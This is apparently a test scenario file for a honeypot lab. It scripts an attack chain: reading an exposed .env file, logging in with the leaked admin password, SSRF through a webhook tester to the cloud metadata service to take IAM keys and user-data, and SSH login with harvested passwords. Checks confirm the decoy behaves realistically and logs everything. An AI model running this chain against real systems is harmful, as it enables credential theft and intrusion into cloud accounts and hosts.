@@ -1,0 +1,60 @@
+{
+  "version": 1,
+  "id": "A-web-bait-chain",
+  "category": "A",
+  "title": "An exposed settings file leads to the site, the cloud keys and the host",
+  "target_environment": "honeypot-lab",
+  "objective": "An attacker finds /.env, logs in to the site with the password in it, has the site's webhook tester read the cloud metadata service, and tries what both gave them over SSH. Each step must work as it would on a real host that made these mistakes, nothing may be dialled, and the evidence must name each planted credential where it was handed out and where it came back.",
+  "preconditions": [
+    {"kind": "target_in_scope", "target": "http"},
+    {"kind": "target_in_scope", "target": "ssh"}
+  ],
+  "synthetic_test_data": {
+    "agent": "synthetic-scanner/1.0"
+  },
+  "steps": [
+    {"id": "env", "kind": "http", "target": "http", "method": "GET", "path": "/.env", "headers": {"User-Agent": "${agent}"}, "take": [{"name": "admin_password", "match": "ADMIN_PASSWORD=\"?([^\"\\s]+)"}, {"name": "sftp_password", "match": "SFTP_PASSWORD=\"?([^\"\\s]+)"}]},
+    {"id": "git", "kind": "http", "target": "http", "method": "GET", "path": "/.git/config"},
+    {"id": "login", "kind": "http", "target": "http", "method": "POST", "path": "/login.php", "headers": {"Content-Type": "application/x-www-form-urlencoded"}, "body": "email=admin%40prod.internal&password={{admin_password}}", "take": [{"name": "session", "match": "PHPSESSID=([a-z0-9]+)"}]},
+    {"id": "role", "kind": "http", "target": "http", "method": "POST", "path": "/webhook.php", "headers": {"Content-Type": "application/x-www-form-urlencoded", "Cookie": "PHPSESSID={{session}}"}, "body": "url=http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2Fiam%2Fsecurity-credentials%2F", "take": [{"name": "role", "match": "HTTP 200\\s+([a-z0-9-]+)"}]},
+    {"id": "keys", "kind": "http", "target": "http", "method": "POST", "path": "/webhook.php", "headers": {"Content-Type": "application/x-www-form-urlencoded", "Cookie": "PHPSESSID={{session}}"}, "body": "url=http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2Fiam%2Fsecurity-credentials%2F{{role}}"},
+    {"id": "userdata", "kind": "http", "target": "http", "method": "POST", "path": "/webhook.php", "headers": {"Content-Type": "application/x-www-form-urlencoded", "Cookie": "PHPSESSID={{session}}"}, "body": "url=http%3A%2F%2F169.254.169.254%2Flatest%2Fuser-data", "take": [{"name": "backup_password", "match": "mysql://backup:([^@]+)@"}]},
+    {"id": "outward", "kind": "http", "target": "http", "method": "POST", "path": "/webhook.php", "headers": {"Content-Type": "application/x-www-form-urlencoded", "Cookie": "PHPSESSID={{session}}"}, "body": "url=http%3A%2F%2F198.51.100.7%2Fsynthetic"},
+    {"id": "shell", "kind": "ssh", "target": "ssh", "user": "deploy", "passwords": ["{{sftp_password}}"], "commands": ["id"]},
+    {"id": "reuse", "kind": "ssh", "target": "ssh", "user": "backup", "passwords": ["{{backup_password}}"]}
+  ],
+  "expected_behaviour": [
+    {"step": "env", "contains": "ADMIN_PASSWORD=", "why": "the settings file is served"},
+    {"step": "git", "contains": "[remote \"origin\"]", "why": "the repository is exposed too"},
+    {"step": "login", "status": 302, "why": "the password in it logs in"},
+    {"step": "login", "contains": "Location: admin.php", "why": "to the admin page"},
+    {"step": "keys", "contains": "AccessKeyId", "why": "the webhook tester shows the role's keys"},
+    {"step": "userdata", "contains": "REGISTRY_PASSWORD=", "why": "and the first-boot script"},
+    {"step": "outward", "contains": "Connection refused", "why": "an address outside is refused, in curl's words"},
+    {"step": "shell", "auth_accepted": true, "why": "the SFTP account opens a shell"},
+    {"step": "shell", "contains": "uid=", "why": "which answers"},
+    {"step": "reuse", "auth_accepted": false, "why": "the database's password is not the host's"}
+  ],
+  "forbidden_behaviour": [
+    {"step": "*", "matches": "(?i)golang|go-http|goroutine|panic", "why": "the server must not reveal it is written in Go, nor crash"},
+    {"step": "outward", "contains": "HTTP 200", "why": "nothing is fetched"}
+  ],
+  "execution_permissions": {
+    "targets": ["http", "ssh"],
+    "protocols": ["http", "ssh"],
+    "max_connections": 9,
+    "max_send_bytes": 8192,
+    "timeout_seconds": 60
+  },
+  "evidence_requirements": [
+    {"service": "http", "kind": "session.input", "step": "env", "detail": {"gave": "web/env-admin"}, "why": "handing out the settings file is recorded, by what it held"},
+    {"service": "http", "kind": "auth.attempt", "step": "login", "detail": {"planted": "web/env-admin", "accepted": "true"}, "why": "the login is known to use the planted password"},
+    {"service": "http", "kind": "request.denied", "step": "keys", "detail": {"reason": "http_ssrf_metadata"}, "why": "the SSRF is recorded as one at the metadata service"},
+    {"service": "http", "kind": "request.denied", "step": "userdata", "detail": {"gave": "metadata/backup-db"}, "why": "and what it gave"},
+    {"service": "http", "kind": "request.denied", "step": "outward", "detail": {"reason": "http_ssrf", "target": "198.51.100.7"}, "why": "so is one at another address"},
+    {"service": "ssh", "kind": "auth.attempt", "step": "shell", "detail": {"planted": "web/env-sftp", "accepted": "true"}, "why": "the shell is known to be opened with the planted password"},
+    {"service": "ssh", "kind": "auth.attempt", "step": "reuse", "detail": {"planted": "metadata/backup-db", "accepted": "false"}, "why": "a planted password is known where it does not work"}
+  ],
+  "success_criteria": ["expected_behaviour_holds", "no_forbidden_behaviour", "evidence_captured"],
+  "cleanup": []
+}
